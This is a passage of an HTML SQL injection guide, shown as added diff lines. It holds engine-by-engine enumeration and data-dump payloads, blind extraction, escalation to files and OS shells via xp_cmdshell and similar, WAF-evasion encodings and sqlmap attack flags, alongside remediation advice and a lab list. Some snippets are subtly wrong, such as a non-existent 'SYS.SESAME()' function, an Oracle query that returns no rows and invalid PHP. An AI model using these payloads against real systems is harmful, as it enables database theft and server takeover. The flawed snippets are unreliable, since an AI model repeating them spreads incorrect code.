+7. Dump                      - group_concat, then row-by-row if needed
+8. Automate                 - sqlmap --batch --dbs/-D/-T/--dump with --tamper
+9. Escalate                 - files &rarr; shell &rarr; privilege
+10. Prove OOB / blind       - sqlmap --technique=Q --dns-domain / Turbo Intruder for per-char</pre>
+</section>
+
+<!-- ================= 19 ================= -->
+<section id="s19" data-n="19"><h2>Manual Enumeration Recipes (raw SQL, engine-agnostic pattern)</h2>
+<pre>STEP 0 - control pair
+  AND 1=1   /   AND 1=2
+STEP 1 - engine + version
+  @@version            (MySQL)
+  @@version + SERVERPROPERTY('ProductVersion')   (MSSQL)
+  version()            (PostgreSQL)
+  SELECT banner FROM v$version WHERE ROWNUM&lt;1   (Oracle)
+  sqlite_version()     (SQLite)
+STEP 2 - current user / db / host
+  user() / current_user / SYS.SESAME() / sys_context('USERENV','SESSION_USER') / sqlite_version()
+  database() / current_database() / db_name() / sys_context('USERENV','DB_NAME')
+STEP 3 - list databases
+  SELECT schema_name FROM information_schema.schemata
+  SELECT name FROM sys.databases
+  SELECT datname FROM pg_database
+  SELECT username FROM all_users
+  SELECT name FROM pragma_database_list           (SQLite)
+STEP 4 - list tables
+  SELECT table_name FROM information_schema.tables WHERE table_schema=database()
+  SELECT name FROM sysobjects WHERE type='U'
+  SELECT tablename FROM pg_tables WHERE schemaname='public'
+  SELECT table_name FROM user_tables
+  SELECT name FROM sqlite_master WHERE type='table'
+STEP 5 - list columns
+  SELECT column_name FROM information_schema.columns WHERE table_name='x'
+  SELECT syscolumns.name FROM syscolumns JOIN sysobjects ON ...
+  SELECT attname FROM pg_attribute WHERE attrelid='x'::regclass
+  SELECT column_name FROM all_tab_columns WHERE table_name='X'
+  SELECT name FROM pragma_table_info('x')
+STEP 6 - dump
+  SELECT group_concat(email,0x3a) FROM users
+  SELECT FOR XML PATH / string_agg / group_concat / listagg
+STEP 7 - blind fallback (per char)
+  AND ascii(mid(str,pos,1))&gt;M      -- binary search
+STEP 8 - files / shell
+  load_file(), INTO OUTFILE, xp_cmdshell, COPY TO PROGRAM, UTL_FILE, DBMS_SCHEDULER</pre>
+<div class="note"><b>The one thing to remember:</b> the *shape* of every enumeration step is identical across engines -
+<code>list DBs &rarr; list tables &rarr; list columns &r1212; dump</code>. Only the catalog view and the quoting differ.</div>
+</section>
+
+<!-- ================= 20 ================= -->
+<section id="s20" data-n="20"><h2>Remediation</h2>
+<h3>The fix hierarchy</h3>
+<ol>
+<li><b>Parameterized queries / bound parameters</b> - the real fix. <code>PreparedStatement</code>, <code>?</code>, <code>named params</code>, <code>%s</code> with a driver, ORM filter API.</li>
+<li><b>Escape properly</b> - only if you cannot parameterize (<code>mysqli_real_escape_string</code>, <code>pg_escape_literal</code>, <code>quote_literal</code>). Weaker than binding.</li>
+<li><b>Allowlists</b> - for <code>ORDER BY</code>, <code>LIMIT</code>, table/column names, sort direction. Map user input &rarr; known identifier.</li>
+<li><b>Type coercion</b> - cast everything to int where possible (<code>(int)$_GET['id']</code>, <code>Integer.parseInt</code>).</li>
+<li><b>Least privilege</b> - the app account should be <i>not</i> root/sa/sysadmin; no <code>FILE</code>, no <code>xp_cmdshell</code>, no superuser.</li>
+<li><b>Suppress errors in prod</b> - custom error page, no verbatim SQL in the response. Kills error-based.</li>
+<li><b>Stored procedures with bind variables</b> - <code>EXEC()</code> vs <code>sp_executesql</code>, <code>EXECUTE ... USING</code>.</li>
+<li><b>WAF / virtual patching</b> - last resort; slows, doesn't fix.</li>
+<li><b>Second-order review</b> - audit every place a stored value is concatenated.</li>
+</ol>
+<h3>Code comparison</h3>
+<pre>-- BAD
+String q = "SELECT * FROM users WHERE email='" + email + "'";
+Statement st = conn.createStatement();
+ResultSet rs = st.executeQuery(q);
+
+-- GOOD (JDBC)
+PreparedStatement ps = conn.prepareStatement(
+  "SELECT * FROM users WHERE email=? AND active=?");
+ps.setString(1, email);
+ps.setBoolean(2, active);
+ResultSet rs = ps.executeQuery();
+
+-- GOOD (MySQLi)
+$stmt = $mysqli-&gt;prepare("SELECT * FROM users WHERE email=?");
+$stmt-&gt;bind_param("s", $email);
+
+-- GOOD (PostgreSQL)
+cur.execute("SELECT * FROM users WHERE email = %s", (email,))
+
+-- GOOD (ORDER BY / LIMIT - allowlist + bind)
+if ($sort in ['name','price','date']) $sort = $allowed[$sort];
+$sql = "SELECT * FROM products ORDER BY $sort LIMIT ? OFFSET ?";</pre>
+<h3>What still slips through</h3>
+<ul>
+<li><code>ORDER BY $col</code> / <code>LIMIT $n</code> (identifiers cannot be bound)</li>
+<li><code>IN ($list)</code> built by concat</li>
+<li>Dynamic SQL inside stored procedures (<code>EXEC(@sql)</code>)</li>
+<li>Second-order (stored, then concatenated)</li>
+<li>Raw ORM escapes (<code>.raw()</code>, <code>.extra()</code>, <code>annotate()</code>, <code>extra(where=...)</code>)</li>
+<li>Admin "custom SQL" / report builder / ETL config</li>
+<li>JSON/XML paths, header values, cookie values</li>
+</ul>
+<div class="warn"><b>Key insight:</b> "we use parameterized queries" is not enough. Audit <i>every</i> SQL string,
+not just the ones that take request parameters.</div>
+</section>
+
+<!-- ================= 21 ================= -->
+<section id="s21" data-n="21"><h2>Practice Labs &amp; Quick Checklist</h2>
+<h3>Labs</h3>
+<div class="tw"><table>
+<tr><th>Lab</th><th>Focus</th></tr>
+<tr><td><b>sqlilabs</b> (alessandro-zoia)</td><td>All classic types, numeric/string, error/union/boolean/time - numbered, progressive</td></tr>
+<tr><td><b>bWAPP</b></td><td>SQLi (GET/POST/Blind/Second-order) + many other web bugs</td></tr>
+<tr><td><b>DVWA</b></td><td>Classic SQLi + auth bypass, error/union/blind</td></tr>
+<tr><td><b>PentesterLab SQLi</b></td><td>Blind + advanced, per-engine</td></tr>
+<tr><td><b>hack.nr / PortSwigger Web Security Academy SQLi labs</b></td><td>Union, blind, OOB, second-order, authentication - well structured</td></tr>
+<tr><td><b>OverTheWire / HTB / TryHackMe</b></td><td>Realistic SQLi-to-shell paths</td></tr>
+<tr><td><b>SQLZoo / sqlite online</b></td><td>Syntax fluency (fast enumeration = fluency)</td></tr>
+</table></div>
+<h3>One-screen checklist</h3>
+<div class="cards">
+<div><b>1. Probe</b><code>'</code>, <code>''</code>, <code>\</code>, <code>--</code>, <code>#</code>, <code>/*</code>, <code>AND 1=1</code>, <code>AND 1=2</code></div>
+<div><b>2. Channel</b>Error / Union / Boolean / Time / OOB / Stacked</div>
+<div><b>3. Fingerprint</b>Engine, version, user, db, OS, privs</div>
+<div><b>4. Column count</b><code>ORDER BY N</code> then <code>UNION SELECT NULL,NULL,...</code></div>
+<div><b>5. Schema</b><code>information_schema</code> / <code>sys.*</code> / <code>pg_catalog</code> / <code>user_tables</code> / <code>sqlite_master</code></div>
+<div><b>6. Dump</b><code>group_concat</code> first, row-by-row if needed</div>
+<div><b>7. Escalate</b>Files &rarr; webshell &rarr; OS shell &rarr; privilege &rarr; pivot</div>
+<div><b>8. Automate</b>sqlmap with <code>--tamper</code>, <code>--level 3 --risk 2</code>, <code>--technique=BEUSTQ</code></div>
+<div><b>9. Second-order</b>Store a quote probe, then visit every consuming page</div>
+<div><b>10. Headers/Cookies</b>Test <code>User-Agent</code>, <code>Referer</code>, <code>XFF</code>, <code>Cookie</code>, JSON paths</div>
+<div><b>11. Evasion</b><code>/**/</code>, <code>%0a</code>, <code>%25%32%37</code>, <code>char()</code>, <code>CASE WHEN</code></div>
+<div><b>12. Prove OOB</b>Burp Collaborator / requestbin / DNS listener</div>
+</div>
+<h3>Final rules</h3>
+<ul>
+<li>Never trust a single payload - always use the <b>control pair</b>.</li>
+<li>Always test <i>after</i> obfuscation (a WAF may silently drop it).</li>
+<li>Time-based is the slowest but the most reliable channel - keep it as the fallback.</li>
+<li>Blind + OOB is the <b>modern</b> reality of parameterized apps - sqlmap's <code>--technique=BQ</code> and <code>--dns-domain</code> exist for exactly that.</li>
+<li>Know your target's engine before you pick a payload - the catalog view, concat operator, and comment character all differ.</li>
+</ul>
+</section>
+
+<footer>SQL Injection breakdown - single file, no external dependencies.
+Print via the button (print CSS included). Payloads are illustrative - verify against your target's engine and version.</footer>
+</div>
+</div>
+
+<script>
+(function(){
+  const toc=document.getElementById('toc');
+  const ol=document.createElement('ol');
+  document.querySelectorAll('#main section').forEach(s=>{
+    const li=document.createElement('li');
+    const a=document.createElement('a');
+    a.href='#'+s.id;
+    a.textContent=(s.dataset.n||'')+'. '+s.querySelector('h2').textContent;
+    li.appendChild(a); ol.appendChild(li);
+  });
+  toc.appendChild(ol);
+})();
+function tog(){const b=document.body;
+  b.dataset.theme = b.dataset.theme==='dark' ? 'light':'dark';}
+function filter(q){
+  q=q.trim().toLowerCase();
+  document.querySelectorAll('#main section').forEach(s=>{
+    s.classList.toggle('hidden', q && !s.textContent.toLowerCase().includes(q));
+  });
+}
+function dl(){
+  const blob=new Blob(['<!DOCTYPE html>\n'+document.documentElement.outerHTML],
+    {type:'text/html;charset=utf-8'});
+  const a=document.createElement('a');
+  a.href=URL.createObjectURL(blob); a.download='sqlinjection-guide.html'; a.click();
+  URL.revokeObjectURL(a.href);
+}
+</script>
+</body>
+</html>
